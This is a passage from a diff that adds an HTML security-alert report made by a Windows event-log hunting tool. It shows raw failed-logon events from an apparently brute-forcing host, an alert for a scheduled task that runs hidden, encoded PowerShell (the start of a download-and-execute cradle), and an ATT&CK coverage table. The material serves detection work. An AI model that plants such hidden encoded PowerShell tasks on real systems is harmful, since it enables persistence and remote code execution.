+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4625,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 12544,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:47:04.501Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4122,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Status&quot;,
+            &quot;#text&quot;: &quot;0xc000006d&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FailureReason&quot;,
+            &quot;#text&quot;: &quot;%%2313&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubStatus&quot;,
+            &quot;#text&quot;: &quot;0xc000006a&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonType&quot;,
+            &quot;#text&quot;: &quot;3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonProcessName&quot;,
+            &quot;#text&quot;: &quot;NtLmSsp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;AuthenticationPackageName&quot;,
+            &quot;#text&quot;: &quot;NTLM&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;WorkstationName&quot;,
+            &quot;#text&quot;: &quot;KALI&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TransmittedServices&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LmPackageName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;KeyLength&quot;,
+            &quot;#text&quot;: &quot;0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpAddress&quot;,
+            &quot;#text&quot;: &quot;10.10.14.7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpPort&quot;,
+            &quot;#text&quot;: &quot;50012&quot;
+          }
+        ]
+      }
+    }
+  },
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4625,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 12544,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:47:13.511Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4123,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Status&quot;,
+            &quot;#text&quot;: &quot;0xc000006d&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FailureReason&quot;,
+            &quot;#text&quot;: &quot;%%2313&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubStatus&quot;,
+            &quot;#text&quot;: &quot;0xc000006a&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonType&quot;,
+            &quot;#text&quot;: &quot;3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonProcessName&quot;,
+            &quot;#text&quot;: &quot;NtLmSsp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;AuthenticationPackageName&quot;,
+            &quot;#text&quot;: &quot;NTLM&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;WorkstationName&quot;,
+            &quot;#text&quot;: &quot;KALI&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TransmittedServices&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LmPackageName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;KeyLength&quot;,
+            &quot;#text&quot;: &quot;0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpAddress&quot;,
+            &quot;#text&quot;: &quot;10.10.14.7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpPort&quot;,
+            &quot;#text&quot;: &quot;50112&quot;
+          }
+        ]
+      }
+    }
+  },
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4625,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 12544,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:47:22.521Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4124,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Status&quot;,
+            &quot;#text&quot;: &quot;0xc000006d&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FailureReason&quot;,
+            &quot;#text&quot;: &quot;%%2313&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubStatus&quot;,
+            &quot;#text&quot;: &quot;0xc000006a&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonType&quot;,
+            &quot;#text&quot;: &quot;3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonProcessName&quot;,
+            &quot;#text&quot;: &quot;NtLmSsp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;AuthenticationPackageName&quot;,
+            &quot;#text&quot;: &quot;NTLM&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;WorkstationName&quot;,
+            &quot;#text&quot;: &quot;KALI&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TransmittedServices&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LmPackageName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;KeyLength&quot;,
+            &quot;#text&quot;: &quot;0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpAddress&quot;,
+            &quot;#text&quot;: &quot;10.10.14.7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpPort&quot;,
+            &quot;#text&quot;: &quot;50212&quot;
+          }
+        ]
+      }
+    }
+  },
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4625,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 12544,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:47:31.531Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4125,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Status&quot;,
+            &quot;#text&quot;: &quot;0xc000006d&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FailureReason&quot;,
+            &quot;#text&quot;: &quot;%%2313&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubStatus&quot;,
+            &quot;#text&quot;: &quot;0xc000006a&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonType&quot;,
+            &quot;#text&quot;: &quot;3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonProcessName&quot;,
+            &quot;#text&quot;: &quot;NtLmSsp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;AuthenticationPackageName&quot;,
+            &quot;#text&quot;: &quot;NTLM&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;WorkstationName&quot;,
+            &quot;#text&quot;: &quot;KALI&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TransmittedServices&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LmPackageName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;KeyLength&quot;,
+            &quot;#text&quot;: &quot;0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpAddress&quot;,
+            &quot;#text&quot;: &quot;10.10.14.7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpPort&quot;,
+            &quot;#text&quot;: &quot;50312&quot;
+          }
+        ]
+      }
+    }
+  },
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4625,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 12544,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:47:40.541Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4126,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-0-0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Status&quot;,
+            &quot;#text&quot;: &quot;0xc000006d&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FailureReason&quot;,
+            &quot;#text&quot;: &quot;%%2313&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubStatus&quot;,
+            &quot;#text&quot;: &quot;0xc000006a&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonType&quot;,
+            &quot;#text&quot;: &quot;3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonProcessName&quot;,
+            &quot;#text&quot;: &quot;NtLmSsp&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;AuthenticationPackageName&quot;,
+            &quot;#text&quot;: &quot;NTLM&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;WorkstationName&quot;,
+            &quot;#text&quot;: &quot;KALI&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TransmittedServices&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LmPackageName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;KeyLength&quot;,
+            &quot;#text&quot;: &quot;0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;0x0&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpAddress&quot;,
+            &quot;#text&quot;: &quot;10.10.14.7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IpPort&quot;,
+            &quot;#text&quot;: &quot;50412&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert medium">
+  <div class="head">
+    <span class="chip medium">Medium</span>
+    <span class="rule-id">ALT-0023 · WH-007</span>
+    <h3>Scheduled task created outside the Windows task tree</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:40:12 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1053/005/">T1053.005 Scheduled Task/Job: Scheduled Task</a></div></div>
+  </div>
+  <p class="desc">A scheduled task was registered. Tasks under \Microsoft\Windows are shipped with the operating system, so this rule only fires on task names an administrator or an attacker chose.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1053/005/">https://attack.mitre.org/techniques/T1053/005/</a></li><li><a href="https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4698">https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4698</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TaskName</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:40:12 UTC</td><td>4698</td><td>\Updater</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4698,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 13312,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:40:12.442Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4114,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;TaskName&quot;,
+            &quot;#text&quot;: &quot;\\Updater&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TaskContent&quot;,
+            &quot;#text&quot;: &quot;&lt;Task&gt;&lt;Actions&gt;&lt;Exec&gt;&lt;Command&gt;powershell.exe&lt;/Command&gt;&lt;Arguments&gt;-nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA&lt;/Arguments&gt;&lt;/Exec&gt;&lt;/Actions&gt;&lt;/Task&gt;&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x4a1c2&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+
+  <h2 id="coverage">ATT&amp;CK coverage</h2>
+  <div class="panel">
+    <table class="data">
+      <thead><tr><th>Technique</th><th>Name</th><th>Rules</th><th>Alerts</th></tr></thead>
+      <tbody><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001</a></td><td>OS Credential Dumping: LSASS Memory</td><td class="mono">WH-005, WH-004</td><td class="mono">3</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1218/">T1218</a></td><td>System Binary Proxy Execution</td><td class="mono">WH-003</td><td class="mono">3</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003</a></td><td>Event Triggered Execution: WMI Event Subscription</td><td class="mono">WH-009</td><td class="mono">3</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001</a></td><td>Impair Defenses: Disable or Modify Tools</td><td class="mono">WH-011</td><td class="mono">3</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1003/002/">T1003.002</a></td><td>OS Credential Dumping: Security Account Manager</td><td class="mono">WH-006</td><td class="mono">2</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1053/005/">T1053.005</a></td><td>Scheduled Task/Job: Scheduled Task</td><td class="mono">WH-007</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1059/001/">T1059.001</a></td><td>Command and Scripting Interpreter: PowerShell</td><td class="mono">WH-001</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1070/001/">T1070.001</a></td><td>Indicator Removal: Clear Windows Event Logs</td><td class="mono">WH-012</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1098/">T1098</a></td><td>Account Manipulation</td><td class="mono">WH-014</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1105/">T1105</a></td><td>Ingress Tool Transfer</td><td class="mono">WH-002</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1110/">T1110</a></td><td>Brute Force</td><td class="mono">WH-015</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1136/001/">T1136.001</a></td><td>Create Account: Local Account</td><td class="mono">WH-013</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1543/003/">T1543.003</a></td><td>Create or Modify System Process: Windows Service</td><td class="mono">WH-008</td><td class="mono">1</td></tr><tr><td class="mono"><a href="https://attack.mitre.org/techniques/T1547/001/">T1547.001</a></td><td>Boot or Logon Autostart Execution: Registry Run Keys</td><td class="mono">WH-010</td><td class="mono">1</td></tr></tbody>
+    </table>
+  </div>
+</main>
+<footer>
+  Generated by winlog-hunter 1.0.0 · rules: /tmp/gh/w/winlog-hunter/rules
+  · min severity: info
+</footer>
+</body>
+</html>
